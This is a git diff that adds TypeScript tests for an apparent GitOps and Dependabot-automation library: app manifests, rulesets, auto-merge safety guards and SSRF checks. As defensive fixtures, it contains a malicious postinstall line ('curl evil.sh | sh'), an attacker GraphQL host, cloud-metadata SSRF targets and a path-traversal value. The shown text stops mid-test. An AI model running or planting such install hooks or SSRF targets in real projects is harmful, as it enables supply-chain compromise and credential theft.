@@ -1,9 +1,31 @@
 import assert from 'node:assert/strict'
 import { test } from 'node:test'
 import * as BlueprintsModule from '../src/blueprints/index.ts'
+import { buildFeaturesGuideMarkdown } from '../src/features-preset.ts'
 import * as DistributionModule from '../src/distribution/index.ts'
 import * as EnumsModule from '../src/enums/index.ts'
 import {
+  buildDependabotRollingPrBody,
+  buildPreCommitHookContent,
+  buildDependabotPoolIssueBody,
+  buildStandardVercelGitDeploymentEnabled,
+  buildWorkflowFiles,
+  createGitopsGitHubClient,
+  DEFAULT_DEPENDABOT_POOL_ISSUE_LABELS,
+  DEFAULT_DEPENDABOT_POOL_LABEL_SPECS,
+  DEFAULT_DEPENDABOT_POOL_PRIORITY,
+  DEPENDABOT_ROLLING_PR_MARKER,
+  evaluateDependabotPromoteSafetyGuard,
+  isDependabotPrSafeMinorOrPatch,
+  isDependabotPromoteScheduleDue,
+  isDependabotSecurityPrTargetingMain,
+  isSafeDependabotAutoMergeFilePath,
+  isTrustedBotPullRequest,
+  normalizeBrokerUrl,
+  resolveDependabotPromoteConfig,
+  resolveDependabotTargetBranch,
+  resolveRepoEggyConfig,
+  validateDependabotPoolBranch,
   CREATE_PAYMENT_GATEWAYS,
   DEFAULT_COMMIT_TYPES,
   EGGY_PRIMARY_PROJECT_TYPES,
@@ -12,6 +34,15 @@ import {
   SHADCN_STYLES,
   SOCIAL_IDENTITY_PROVIDERS,
   buildRulesetPayloads,
+  applyRepositoryGovernance,
+  formatUnsupportedPrivateRepoRulesetsMessage,
+  UnsupportedPrivateRepoRulesetsError,
+  KNOWN_EGGY_GITHUB_APPS,
+  EGGY_STAGE_ENVIRONMENTS,
+  resolveEggyAppSlugForUrl,
+  resolveKnownEggyAppId,
+  resolveEnvironmentEggyAppId,
+  resolveEnvironmentBypassAppIds,
   coerceEnumValue,
   compareSemver,
   createDefaultUserConfiguration,
@@ -79,9 +110,11 @@ test('@eggysh/core preset codecs, signed rulesets, eggysh/gitops workflow refs, 
   const shadcn = decodeShadcnPresetToken('b44FiwNyC')
   assert.equal(shadcn.style, 'maia')
 
-  const decodedPreset = decodeEggyCreatePresetToken('e09m')
-  const reencoded = encodeEggyCreatePresetToken(decodedPreset)
-  assert.equal(decodeEggyCreatePresetToken(reencoded).architecture, decodedPreset.architecture)
+  const decodedLegacyPreset = decodeEggyCreatePresetToken('e09m')
+  const reencoded = encodeEggyCreatePresetToken(decodedLegacyPreset)
+  assert.equal(reencoded.length, 9)
+  assert.match(reencoded, /^e[0-9A-Za-z]{8}$/)
+  assert.equal(decodeEggyCreatePresetToken(reencoded).architecture, decodedLegacyPreset.architecture)
 
   assert.match(PUBLISHED_ACTION_REFS.eggyAppPlaceholder, /^eggysh\/gitops@0{40}/)
 
@@ -158,4 +191,1464 @@ test('@eggysh/core Single Source of Truth enums (Rules A + B) & modular domain s
   assert.equal(typeof DistributionModule.buildFourStageDockerPublishWorkflowYaml, 'function')
   assert.equal(typeof BlueprintsModule.buildEggyDirectoryReadme, 'function')
   assert.equal(typeof ScaffoldingModule.generateAllConfigurationArtifacts, 'function')
+})
+
+test('@eggysh/core 5-Stage GitHub App manifests (1 Public + 4 Private) & auto-provisioner script', () => {
+  const manifests = DistributionModule.buildFiveStageGitHubAppManifests({
+    repoName: 'my-github-app',
+    description: 'Automated PR reviewer',
+    stageUrls: {
+      prod: 'https://my-app.eggy.sh',
+      hot: 'https://hot.my-app.eggy.sh',
+      stg: 'https://stg.my-app.eggy.sh',
+      dev: 'https://dev.my-app.eggy.sh',
+    },
+    permissionPreset: 'checks-and-prs',
+    webhookEvents: 'pull_request,push',
+  })
+
+  assert.deepEqual(
+    manifests.map((m) => m.stage),
+    ['prod', 'hot', 'stg', 'dev', 'local']
+  )
+  assert.equal(manifests[0]!.isPublic, true)
+  assert.equal(manifests.slice(1).every((m) => m.isPublic === false), true)
+  assert.equal(manifests[4]!.webhookActive, false)
+  assert.equal(manifests[4]!.appUrl, 'http://localhost:3000')
+  assert.equal(manifests[4]!.envFile, '.env')
+
+  for (const m of manifests) {
+    assert.ok(m.name.length >= 1 && m.name.length <= 34)
+    const parsed = JSON.parse(m.manifestJson) as {
+      name: string
+      public: boolean
+      hook_attributes: { url: string; active: boolean }
+      callback_urls: string[]
+    }
+    assert.equal(parsed.name, m.name)
+    assert.equal(parsed.public, m.isPublic)
+    assert.ok(parsed.hook_attributes.url.startsWith('https://'))
+    assert.equal(parsed.hook_attributes.active, m.webhookActive)
+    assert.equal(parsed.callback_urls[0], m.callbackUrl)
+  }
+
+  const eggySpecs = DistributionModule.buildFiveStageGitHubAppManifests({
+    repoName: 'eggysh',
+    exactBaseSlug: 'eggysh',
+    stageUrls: {
+      prod: 'https://eggy.sh',
+      hot: 'https://hot.eggy.sh',
+      stg: 'https://stg.eggy.sh',
+      dev: 'https://dev.eggy.sh',
+    },
+  })
+  assert.deepEqual(
+    eggySpecs.map((s) => s.name),
+    ['eggysh', 'eggysh-hot', 'eggysh-stg', 'eggysh-dev', 'eggysh-local']
+  )
+
+  const provisionScript = DistributionModule.buildGitHubAppProvisionScriptMjs({
+    defaultOrg: 'eggysh',
+    defaultRepoName: 'eggysh',
+  })
+  assert.equal(provisionScript.includes('shell: true'), false)
+  assert.equal(provisionScript.includes("redirect: 'error'"), true)
+  assert.equal(provisionScript.includes('AbortSignal.timeout'), true)
+  assert.equal(provisionScript.includes('timingSafeEqual'), true)
+})
+
+test('core security hardening: workflow permissions, state-aware hook diff, GraphQL host pinning, & SSRF guard', () => {
+  const hook = buildPreCommitHookContent(['main', 'dev'])
+  assert.equal(hook.includes('--diff-filter=ACMRT'), true)
+  assert.equal(hook.includes("awk '/^@@ /{h=1;next}"), true)
+  assert.equal(hook.includes('.dev\\.vars'), true)
+
+  const splitWorkflows = buildWorkflowFiles(createDefaultUserConfiguration('general'))
+  const prYml = splitWorkflows.find((f: { path: string; content: string }) => f.path.endsWith('/pr.yml'))?.content ?? ''
+  assert.equal(prYml.includes('checks: write'), true)
+  assert.equal(prYml.includes('pull-requests: write'), true)
+
+  assert.throws(
+    () =>
+      createGitopsGitHubClient({
+        token: 'tok',
+        repository: 'eggysh/core',
+        apiUrl: 'https://api.github.com',
+        graphqlUrl: 'https://evil.example.com/graphql',
+      }),
+    /must match GITHUB_API_URL host/
+  )
+
+  assert.throws(
+    () => normalizeBrokerUrl('https://169.254.169.254'),
+    /disallowed private or rebinding host/
+  )
+})
+
+test('dependabot virtual draft pool config, security PR retarget guard, grouped dependabot.yml, & vercel suppression', () => {
+  const defaultCfg = resolveRepoEggyConfig(null)
+  assert.equal(defaultCfg.dependabotMode, 'draft-pool')
+
+  const invalidModeCfg = resolveRepoEggyConfig(JSON.stringify({ dependabotMode: 'unexpected' }))
+  assert.equal(invalidModeCfg.dependabotMode, 'draft-pool')
+
+  const autoMergeCfg = resolveRepoEggyConfig(JSON.stringify({ dependabotMode: 'auto-merge' }))
+  assert.equal(autoMergeCfg.dependabotMode, 'auto-merge')
+
+  const devRule = defaultCfg.branchMatrix.targets.get('dev')
+  assert.equal(
+    isTrustedBotPullRequest({
+      headRef: 'dependabot/npm_and_yarn/lodash-4.17.21',
+      authorLogin: 'dependabot[bot]',
+      authorType: 'Bot',
+      isSameRepo: true,
+      targetRule: devRule,
+    }),
+    true
+  )
+  assert.equal(
+    isTrustedBotPullRequest({
+      headRef: 'dependabot/npm_and_yarn/lodash-4.17.21',
+      authorLogin: 'dependabot[bot]',
+      authorType: 'User',
+      isSameRepo: true,
+      targetRule: devRule,
+    }),
+    false
+  )
+  assert.equal(
+    isTrustedBotPullRequest({
+      headRef: 'dependabot/npm_and_yarn/lodash-4.17.21',
+      authorLogin: 'dependabot[bot]',
+      authorType: 'Bot',
+      isSameRepo: false,
+      targetRule: devRule,
+    }),
+    false
+  )
+
+  assert.equal(
+    isDependabotSecurityPrTargetingMain({
+      headRef: 'dependabot/npm_and_yarn/lodash-4.17.21',
+      baseRef: 'main',
+      authorLogin: 'dependabot[bot]',
+      authorType: 'Bot',
+      isSameRepo: true,
+      config: defaultCfg,
+    }),
+    true
+  )
+  assert.equal(
+    isDependabotSecurityPrTargetingMain({
+      headRef: 'dependabot/npm_and_yarn/lodash-4.17.21',
+      baseRef: 'main',
+      authorLogin: 'dependabot[bot]',
+      authorType: 'User',
+      isSameRepo: true,
+      config: defaultCfg,
+    }),
+    false
+  )
+  assert.equal(
+    isDependabotSecurityPrTargetingMain({
+      headRef: 'dependabot/npm_and_yarn/lodash-4.17.21',
+      baseRef: 'main',
+      authorLogin: 'dependabot[bot]',
+      authorType: 'Bot',
+      isSameRepo: false,
+      config: defaultCfg,
+    }),
+    false
+  )
+  assert.equal(
+    isDependabotSecurityPrTargetingMain({
+      headRef: 'feat/evil',
+      baseRef: 'main',
+      authorLogin: 'dependabot[bot]',
+      authorType: 'Bot',
+      isSameRepo: true,
+      config: defaultCfg,
+    }),
+    false
+  )
+  assert.equal(
+    isDependabotSecurityPrTargetingMain({
+      headRef: 'dependabot/npm_and_yarn/lodash-4.17.21',
+      baseRef: 'dev',
+      authorLogin: 'dependabot[bot]',
+      authorType: 'Bot',
+      isSameRepo: true,
+      config: defaultCfg,
+    }),
+    false
+  )
+
+  const artifacts = generateAllConfigurationArtifacts(createDefaultUserConfiguration('general'))
+  const dependabotFile = artifacts.find((f) => f.path === '.github/dependabot.yml')?.content ?? ''
+  assert.equal(dependabotFile.includes('npm-minor-and-patch:'), true)
+  assert.equal(dependabotFile.includes('open-pull-requests-limit: 5'), true)
+  assert.equal(dependabotFile.includes('day: monday'), true)
+  assert.equal(dependabotFile.includes('- "dependencies"'), true)
+
+  const vercelDeployment = buildStandardVercelGitDeploymentEnabled()
+  assert.equal(vercelDeployment['dependabot/**'], false)
+  assert.equal(vercelDeployment['renovate/**'], false)
+  assert.equal(vercelDeployment['stepsecurity/**'], false)
+
+  // CodeRabbit SSRF, App-ID, & Cooldown regression assertions
+  assert.throws(() => normalizeBrokerUrl('https://[::ffff:10.0.0.1]'), /disallowed/)
+  assert.throws(() => normalizeBrokerUrl('https://foo.local.'), /disallowed/)
+  assert.equal(resolveKnownEggyAppId('constructor'), null)
+  assert.equal(
+    resolveEnvironmentEggyAppId({ GITHUB_APP_ID: '6300616oops', GITHUB_APP_SLUG: 'eggysh' }),
+    6149935
+  )
+  const customCooldownArtifacts = generateAllConfigurationArtifacts({
+    ...createDefaultUserConfiguration('fullstack'),
+    workflowMode: 'app' as const,
+    dependabotPromote: { cooldownDays: 30 }
+  })
+  const customDependabotYml =
+    customCooldownArtifacts.find((f) => f.path === '.github/dependabot.yml')?.content ?? ''
+  assert.match(customDependabotYml, /default-days: 30/)
+})
+
+test('dependabotMode branch-pool: bot-only branchMatrix, Git D/F collision guard, SemVer minor/patch classifier, & 6th ruleset', () => {
+  const poolCfg = resolveRepoEggyConfig(
+    JSON.stringify({ dependabotMode: 'branch-pool' })
+  )
+  assert.equal(poolCfg.dependabotMode, 'branch-pool')
+  assert.equal(poolCfg.dependabotPoolBranch, 'chore/dependabot')
+  assert.equal(resolveDependabotTargetBranch(poolCfg), 'chore/dependabot')
+
+  const poolRule = poolCfg.branchMatrix.targets.get('chore/dependabot')
+  assert.ok(poolRule)
+  assert.deepEqual(poolRule.allowedSources, [])
+  assert.deepEqual(poolRule.allowedPrefixes, [])
+  assert.equal(poolRule.allowedBots.length > 0, true)
+
+  // Human PR targeting chore/dependabot is blocked
+  const humanToPool = validatePullRequest({
+    prTitle: 'feat: sneak code',
+    prBody: 'Closes #1',
+    baseRef: 'chore/dependabot',
+    headRef: 'feat/sneak-code',
+    isSameRepo: true,
+    authorLogin: 'attacker',
+    authorType: 'User',
+    linkedIssues: [{ number: 1, title: 'feat: sneak code', state: 'open', isPullRequest: false }],
+    branchMatrix: poolCfg.branchMatrix,
+  })
+  assert.equal(humanToPool.ok, false)
+
+  // Verified dependabot[bot] PR targeting chore/dependabot is allowed
+  const botToPool = validatePullRequest({
+    prTitle: 'chore(deps): bump lodash from 4.17.20 to 4.17.21',
+    prBody: '',
+    baseRef: 'chore/dependabot',
+    headRef: 'dependabot/npm_and_yarn/lodash-4.17.21',
+    isSameRepo: true,
+    authorLogin: 'dependabot[bot]',
+    authorType: 'Bot',
+    branchMatrix: poolCfg.branchMatrix,
+  })
+  assert.equal(botToPool.ok, true)
+
+  // Git D/F collision guard rejects literal `dependabot` or `dependabot/*`
+  assert.throws(
+    () =>
+      validateDependabotPoolBranch('dependabot', {
+        mainBranch: 'main',
+        devBranch: 'dev',
+        hotfixBranch: 'hotfix',
+      }),
+    /collide with bot PR refs/
+  )
+
+  // SemVer minor/patch classifier fails closed on major, 0.x minor, and unknown bumps
+  assert.equal(
+    isDependabotPrSafeMinorOrPatch({ title: 'chore(deps): bump lodash from 4.17.20 to 4.17.21' }),
+    true
+  )
+  assert.equal(
+    isDependabotPrSafeMinorOrPatch({ title: 'chore(deps): bump react from 18.2.0 to 18.3.1' }),
+    true
+  )
+  assert.equal(
+    isDependabotPrSafeMinorOrPatch({
+      title: 'chore(deps): bump the npm-minor-and-patch group with 4 updates',
+      body: 'Updates lodash from 4.17.20 to 4.17.21\nUpdates zod from 3.23.0 to 3.23.8'
+    }),
+    true
+  )
+  assert.equal(
+    isDependabotPrSafeMinorOrPatch({
+      title: 'chore(deps): bump the codeql-action group with 2 updates'
+    }),
+    false
+  )
+  assert.throws(
+    () =>
+      validateDependabotPoolBranch('chore/dev/deps', {
+        mainBranch: 'main',
+        devBranch: 'chore/dev',
+        hotfixBranch: 'hotfix'
+      }),
+    /protected branches/
+  )
+  assert.equal(
+    isDependabotPrSafeMinorOrPatch({ title: 'chore(deps): bump react from 18.3.1 to 19.0.0' }),
+    false
+  )
+  assert.equal(
+    isDependabotPrSafeMinorOrPatch({ title: 'chore(deps): bump hono from 0.1.0 to 0.2.0' }),
+    false
+  )
+  assert.equal(
+    isDependabotPrSafeMinorOrPatch({ title: 'chore(deps): update dependencies' }),
+    false
+  )
+
+  // Ruleset builder emits 5 rulesets by default, 6 when dependabotPoolBranch is set
+  const defaultRulesets = buildRulesetPayloads({
+    mode: 'personal',
+    mainBranch: 'main',
+    devBranch: 'dev',
+  })
+  assert.equal(defaultRulesets.length, 5)
+
+  const poolRulesets = buildRulesetPayloads({
+    mode: 'personal',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dependabotPoolBranch: 'chore/dependabot',
+    eggyAppId: 12345,
+  })
+  assert.equal(poolRulesets.length, 6)
+  assert.equal(poolRulesets[5]?.name, 'Eggy dependabot Pool Protection')
+
+  // Default scaffolding preset: Eggy App mode auto-enables `branch-pool` (`chore/dependabot`) + 6th ruleset,
+  // while standalone Actions mode defaults to `draft-pool` (`dev`).
+  const appArtifacts = generateAllConfigurationArtifacts({
+    ...createDefaultUserConfiguration('general'),
+    workflowMode: 'app',
+  })
+  const appEggyJson = JSON.parse(
+    appArtifacts.find((f) => f.path === '.github/eggy.json')?.content ?? '{}'
+  ) as { dependabotMode?: string; dependabotPoolBranch?: string }
+  assert.equal(appEggyJson.dependabotMode, 'branch-pool')
+  assert.equal(appEggyJson.dependabotPoolBranch, 'chore/dependabot')
+  const appDependabot = appArtifacts.find((f) => f.path === '.github/dependabot.yml')?.content ?? ''
+  assert.equal(appDependabot.includes('target-branch: "chore/dependabot"'), true)
+  const appRulesetsPreview = JSON.parse(
+    appArtifacts.find((f) => f.path === 'rulesets.preview.json')?.content ?? '[]'
+  ) as Array<{ name?: string }>
+  assert.equal(appRulesetsPreview.length, 6)
+  assert.equal(appRulesetsPreview[5]?.name, 'Eggy dependabot Pool Protection')
+
+  const actionsArtifacts = generateAllConfigurationArtifacts({
+    ...createDefaultUserConfiguration('general'),
+    workflowMode: 'split-actions',
+  })
+  const actionsEggyJson = JSON.parse(
+    actionsArtifacts.find((f) => f.path === '.github/eggy.json')?.content ?? '{}'
+  ) as { dependabotMode?: string; dependabotPoolBranch?: string }
+  assert.equal(actionsEggyJson.dependabotMode, 'draft-pool')
+  assert.equal(actionsEggyJson.dependabotPoolBranch, undefined)
+  const actionsDependabot =
+    actionsArtifacts.find((f) => f.path === '.github/dependabot.yml')?.content ?? ''
+  assert.equal(actionsDependabot.includes('target-branch: "dev"'), true)
+})
+
+test('5-environment Eggy App registry, multi-app bypass_actors, and progressive 422 fallback', async () => {
+  assert.equal(KNOWN_EGGY_GITHUB_APPS.eggysh, 6149935)
+  assert.equal(KNOWN_EGGY_GITHUB_APPS['eggysh-hot'], 6300616)
+  assert.equal(KNOWN_EGGY_GITHUB_APPS['eggysh-stg'], 6300614)
+  assert.equal(KNOWN_EGGY_GITHUB_APPS['eggysh-dev'], 6151206)
+  assert.equal(KNOWN_EGGY_GITHUB_APPS['eggysh-local'], 6300610)
+
+  assert.equal(resolveKnownEggyAppId(' EGGYSH-STG '), 6300614)
+  assert.equal(resolveKnownEggyAppId('unknown-app'), null)
+
+  assert.equal(
+    resolveEnvironmentEggyAppId({ GITHUB_APP_ID: '6300616', GITHUB_APP_SLUG: 'eggysh' }),
+    6300616
+  )
+  assert.equal(
+    resolveEnvironmentEggyAppId({ GITHUB_APP_SLUG: 'eggysh-local' }),
+    6300610
+  )
+  assert.deepEqual(
+    resolveEnvironmentBypassAppIds({
+      GITHUB_APP_SLUG: 'eggysh-dev',
+      EGGY_BYPASS_APP_IDS: '6149935, 6151206, invalid, 6300614, 0, -5'
+    }),
+    [6151206, 6149935, 6300614]
+  )
+
+  const multiAppRulesets = buildRulesetPayloads({
+    mode: 'organization',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dependabotPoolBranch: 'chore/dependabot',
+    eggyAppId: 6151206,
+    eggyAppIds: [6149935, 6151206, 6300614]
+  })
+  assert.equal(multiAppRulesets.length, 6)
+  assert.deepEqual(multiAppRulesets[0]?.bypass_actors, [])
+  assert.deepEqual(multiAppRulesets[3]?.bypass_actors, [])
+  assert.deepEqual(multiAppRulesets[4]?.bypass_actors, [])
+  const expectedActors = [
+    { actor_id: 6151206, actor_type: 'Integration', bypass_mode: 'always' },
+    { actor_id: 6149935, actor_type: 'Integration', bypass_mode: 'always' },
+    { actor_id: 6300614, actor_type: 'Integration', bypass_mode: 'always' }
+  ]
+  assert.deepEqual(multiAppRulesets[1]?.bypass_actors, expectedActors)
+  assert.deepEqual(multiAppRulesets[2]?.bypass_actors, expectedActors)
+  assert.deepEqual(multiAppRulesets[5]?.bypass_actors, expectedActors)
+
+  const putCalls: Array<{ path: string; actors: unknown[] }> = []
+  const mockGh = {
+    repository: 'eggysh/core',
+    async rest<T = unknown>(
+      path: string,
+      opts?: { method?: string; body?: unknown }
+    ): Promise<{ ok: boolean; status: number; data: T }> {
+      if (path === '/repos/eggysh/core') {
+        return { ok: true, status: 200, data: { default_branch: 'main', private: false } as T }
+      }
+      if (path === '/repos/eggysh/core/git/ref/heads/dev') {
+        return { ok: true, status: 200, data: { object: { sha: 'abc1234' } } as T }
+      }
+      if (path.startsWith('/repos/eggysh/core/rulesets?')) {
+        return {
+          ok: true,
+          status: 200,
+          data: [
+            { id: 1, name: 'Eggy main Protection' },
+            { id: 2, name: 'Eggy dev Protection' },
+            { id: 3, name: 'Eggy release Protection' },
+            { id: 4, name: 'Eggy SemVer Tag Protection' },
+            { id: 5, name: 'Eggy Floating Tag Protection' },
+            { id: 6, name: 'Eggy dependabot Pool Protection' }
+          ] as T
+        }
+      }
+      if (opts?.method === 'PUT' && path.startsWith('/repos/eggysh/core/rulesets/')) {
+        const body = opts.body as { bypass_actors?: unknown[] }
+        const actors = Array.isArray(body?.bypass_actors) ? body.bypass_actors : []
+        putCalls.push({ path, actors })
+        if (actors.length > 1) {
+          return { ok: false, status: 422, data: { message: 'Uninstalled secondary app' } as T }
+        }
+        return { ok: true, status: 200, data: {} as T }
+      }
+      return { ok: true, status: 200, data: {} as T }
+    }
+  }
+
+  const govRes = await applyRepositoryGovernance(mockGh, {
+    mode: 'personal',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dependabotPoolBranch: 'chore/dependabot',
+    eggyAppId: 6149935,
+    eggyAppIds: [9999999]
+  })
+  assert.equal(govRes.rulesetsApplied, true)
+  assert.equal(govRes.warnings.length, 0)
+  assert.equal(putCalls.some((c) => c.path.endsWith('/rulesets/6') && c.actors.length === 1), true)
+
+  assert.deepEqual(
+    DEFAULT_DEPENDABOT_POOL_ISSUE_LABELS,
+    ['dependencies', 'do-not-close']
+  )
+  assert.equal(DEFAULT_DEPENDABOT_POOL_LABEL_SPECS.length, 2)
+  assert.equal(DEFAULT_DEPENDABOT_POOL_PRIORITY, 'Low')
+  const poolBody = buildDependabotPoolIssueBody({
+    owner: 'eggysh',
+    repo: 'platform'
+  })
+  assert.match(poolBody, /\[`chore\/dependabot`\]\(https:\/\/github\.com\/eggysh\/platform\/tree\/chore\/dependabot\)/)
+  assert.match(poolBody, /\[`dependabot\[bot\]`\]\(https:\/\/github\.com\/dependabot\)/)
+  assert.match(poolBody, /\[`dev`\]\(https:\/\/github\.com\/eggysh\/platform\/tree\/dev\)/)
+  assert.match(poolBody, /\[`eggy deps promote`\]\(https:\/\/docs\.eggy\.sh\/cli\/deps#promote\)/)
+  assert.match(poolBody, /\[`eggy dependabot promote`\]\(https:\/\/docs\.eggy\.sh\/cli\/dependabot#promote\)/)
+  assert.match(poolBody, /\[`chore: dependabot`\]\(https:\/\/github\.com\/eggysh\/platform\/compare\/dev\.\.\.chore\/dependabot\)/)
+  assert.match(poolBody, /> \[!IMPORTANT\]/)
+  assert.match(poolBody, /automatically closed/)
+  assert.match(poolBody, /automatically deleted/)
+  assert.match(poolBody, /automatically creates a fresh/)
+  assert.doesNotMatch(poolBody, /permanently/i)
+  assert.match(poolBody, /<!-- eggy-existing-branch: chore\/dependabot -->/)
+
+  const defaultReadinessMd = ScaffoldingModule.buildProductionReadinessMarkdown({
+    repoName: 'demo',
+    mainBranch: 'main',
+    devBranch: 'dev'
+  })
+  assert.match(defaultReadinessMd, /updates with a 7-day supply-chain cooldown targeting `dev` active\./)
+
+  const poolReadinessMd = ScaffoldingModule.buildProductionReadinessMarkdown({
+    repoName: 'demo',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dependabotTargetBranch: 'chore/dependabot'
+  })
+  assert.match(poolReadinessMd, /updates with a 7-day supply-chain cooldown targeting `chore\/dependabot` active\./)
+
+  const appCfg = {
+    ...createDefaultUserConfiguration('fullstack'),
+    workflowMode: 'app' as const
+  }
+  const appArtifacts = generateAllConfigurationArtifacts(appCfg)
+  const appDependabotYml = appArtifacts.find((f) => f.path === '.github/dependabot.yml')?.content ?? ''
+  const appEggyJson = appArtifacts.find((f) => f.path === '.github/eggy.json')?.content ?? ''
+  const appReadinessMd = appArtifacts.find((f) => f.path === 'eggy/PRODUCTION_READINESS.md')?.content ?? ''
+  assert.match(appDependabotYml, /target-branch: "chore\/dependabot"/)
+  assert.match(appDependabotYml, /cooldown:\n\s+default-days: 7/)
+  assert.match(appReadinessMd, /updates with a 7-day supply-chain cooldown targeting `chore\/dependabot` active\./)
+  const parsedAppEggy = JSON.parse(appEggyJson) as {
+    dependabotMode?: string
+    dependabotPoolBranch?: string
+    dependabotPromote?: { mode?: string; schedule?: string; day?: string }
+  }
+  assert.equal(parsedAppEggy.dependabotMode, 'branch-pool')
+  assert.equal(parsedAppEggy.dependabotPoolBranch, 'chore/dependabot')
+  assert.deepEqual(parsedAppEggy.dependabotPromote, {
+    mode: 'rolling-pr',
+    schedule: 'weekly',
+    day: 'wednesday'
+  })
+
+  // 3-Layer Dependabot Promote policy, schedule, and 6 hard security guardrails
+  const defaultPromote = resolveDependabotPromoteConfig(undefined)
+  assert.equal(defaultPromote.mode, 'rolling-pr')
+  assert.equal(defaultPromote.schedule, 'weekly')
+  assert.equal(defaultPromote.day, 'wednesday')
+  assert.equal(defaultPromote.cooldownDays, 7)
+  assert.equal(defaultPromote.poolSoakHours, 24)
+  assert.equal(defaultPromote.dormancyDays, 90)
+
+  const autoMergeDefault = resolveDependabotPromoteConfig({
+    mode: 'auto-merge',
+    day: 'friday',
+    cooldownDays: 99,
+    poolSoakHours: -5,
+    dormancyDays: 500
+  })
+  assert.equal(autoMergeDefault.mode, 'auto-merge')
+  assert.equal(autoMergeDefault.schedule, 'biweekly')
+  assert.equal(autoMergeDefault.day, 'wednesday')
+  assert.equal(autoMergeDefault.cooldownDays, 30)
+  assert.equal(autoMergeDefault.poolSoakHours, 0)
+  assert.equal(autoMergeDefault.dormancyDays, 365)
+
+  const parsedWithPromote = resolveRepoEggyConfig(
+    JSON.stringify({
+      dependabotMode: 'branch-pool',
+      dependabotPoolBranch: 'chore/dependabot',
+      dependabotPromote: { mode: 'auto-merge', schedule: 'monthly', day: 'tuesday' }
+    })
+  )
+  assert.equal(parsedWithPromote.dependabotPromote?.mode, 'auto-merge')
+  assert.equal(parsedWithPromote.dependabotPromote?.schedule, 'monthly')
+  assert.equal(parsedWithPromote.dependabotPromote?.day, 'tuesday')
+
+  // Schedule due checks (2026-07-01 is 1st Wednesday, 2026-07-08 is 2nd Wednesday, 2026-07-15 is 3rd Wednesday)
+  assert.equal(isDependabotPromoteScheduleDue(defaultPromote, new Date('2026-07-01T09:00:00Z')), true)
+  assert.equal(isDependabotPromoteScheduleDue(defaultPromote, new Date('2026-07-08T09:00:00Z')), true)
+  assert.equal(isDependabotPromoteScheduleDue(defaultPromote, new Date('2026-07-03T09:00:00Z')), false)
+  const biweeklyPolicy = resolveDependabotPromoteConfig({ mode: 'auto-merge', schedule: 'biweekly', day: 'wednesday' })
+  assert.equal(isDependabotPromoteScheduleDue(biweeklyPolicy, new Date('2026-07-01T09:00:00Z')), true)
+  assert.equal(isDependabotPromoteScheduleDue(biweeklyPolicy, new Date('2026-07-08T09:00:00Z')), false)
+  assert.equal(isDependabotPromoteScheduleDue(biweeklyPolicy, new Date('2026-07-15T09:00:00Z')), true)
+  const monthlyPolicy = resolveDependabotPromoteConfig({ mode: 'auto-merge', schedule: 'monthly', day: 'wednesday' })
+  assert.equal(isDependabotPromoteScheduleDue(monthlyPolicy, new Date('2026-07-01T09:00:00Z')), true)
+  assert.equal(isDependabotPromoteScheduleDue(monthlyPolicy, new Date('2026-07-15T09:00:00Z')), false)
+
+  assert.equal(isSafeDependabotAutoMergeFilePath('package.json'), true)
+  assert.equal(isSafeDependabotAutoMergeFilePath('pnpm-lock.yaml'), true)
+  assert.equal(isSafeDependabotAutoMergeFilePath('.github/workflows/ci.yml'), true)
+  assert.equal(isSafeDependabotAutoMergeFilePath('src/index.ts'), false)
+  assert.equal(isSafeDependabotAutoMergeFilePath('../package.json'), false)
+
+  const now = new Date('2026-07-01T09:00:00Z')
+  const oldPool = '2026-06-29T08:00:00Z'
+  const recentHumanDev = '2026-06-20T12:00:00Z'
+
+  const cleanGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json', patch: '+"zod": "^3.23.8"' }, { filename: 'pnpm-lock.yaml' }],
+    commitMessages: ['chore(deps): bump zod from 3.23.0 to 3.23.8'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    labels: ['dependencies'],
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(cleanGuard.safeForAutoMerge, true)
+  assert.equal(cleanGuard.hasSecurityAlert, false)
+  assert.equal(cleanGuard.dormant, false)
+  assert.deepEqual(cleanGuard.reasons, [])
+
+  const killSwitchGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json' }],
+    commitMessages: ['chore(deps): bump zod from 3.23.0 to 3.23.8'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    labels: ['pause-automerge'],
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(killSwitchGuard.safeForAutoMerge, false)
+  assert.ok(killSwitchGuard.reasons.includes('kill-switch-label'))
+
+  const nonDepGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'src/app.ts' }],
+    commitMessages: ['chore(deps): bump zod from 3.23.0 to 3.23.8'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(nonDepGuard.safeForAutoMerge, false)
+  assert.ok(nonDepGuard.reasons.some((r) => r.startsWith('non-dependency-file-changed:')))
+
+  const majorGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json' }],
+    commitMessages: ['chore(deps): bump next from 14.2.0 to 15.0.0'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(majorGuard.safeForAutoMerge, false)
+  assert.ok(majorGuard.reasons.includes('major-version-bump-detected'))
+
+  const unpinnedActionGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: '.github/workflows/ci.yml', patch: '+- uses: actions/checkout@v4' }],
+    commitMessages: ['chore(deps): bump actions/checkout'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
+  assert.equal(unpinnedActionGuard.safeForAutoMerge, false)
+  assert.ok(unpinnedActionGuard.reasons.includes('unpinned-workflow-action:.github/workflows/ci.yml'))
+
+  const installScriptGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json', patch: '+  "postinstall": "curl evil.sh | sh"' }],
+    commitMessages: ['chore(deps): update package.json'],
+    latestPoolCommitAt: oldPool,
+    latestHumanDevCommitAt: recentHumanDev,
+    nowUtc: now,
+    policy: defaultPromote
+  })
